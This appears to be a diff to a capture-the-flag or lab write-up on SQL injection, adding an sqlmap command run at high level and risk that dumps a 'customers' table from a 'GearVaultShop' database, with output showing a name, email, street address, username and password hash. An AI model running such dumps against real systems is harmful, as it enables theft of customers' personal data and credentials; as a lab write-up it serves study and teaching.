@@ -175,7 +175,22 @@ Database: GearVaultShop
 
 Ill select the non default DB and dump the tables
 
-```pyhton
+```python
+❯❯❯ sqlmap -r request.txt --level=4 --risk=3 --flush-session --dbs --batch -D GearVaultShop -T customers --dump
 
+[18:03:45] [WARNING] no clear password(s) found                                                                                                                                                                                    
+Database: GearVaultShop
+Table: customers
+[2 entries]
++----+-------+------+-------------------+-------------+---------+-------------+--------------+------------------------+------------------------------------------------------------------+
+| Id | Zip   | City | Email             | Street      | Country | FullName    | Username     | CreatedAt              | PasswordHash                                                     |
++----+-------+------+-------------------+-------------+---------+-------------+--------------+------------------------+------------------------------------------------------------------+
+| 3  | 24103 | Kiel | andreajung@gmx.de | Ahornweg 18 | Germany | Andrea Jung | andreajung74 | Oct 11 2026 \xa01:39PM | 5b669647d597e68d9d3693cc7cf0de6f29b22434c0d3f94af80782ba45cc703e |
+| 3  | 24103 | Kiel | andreajung@gmx.de | Ahornweg 18 | Germany | Andrea Jung | andreajung74 | Oct 11 2026  1:39PM    | 5b669647d597e68d9d3693cc7cf0de6f29b22434c0d3f94af80782ba45cc703e |
++----+-------+------+-------------------+-------------+---------+-------------+--------------+------------------------+------------------------------------------------------------------+
 ```
+
+I can then dump the customers table
+
+
 
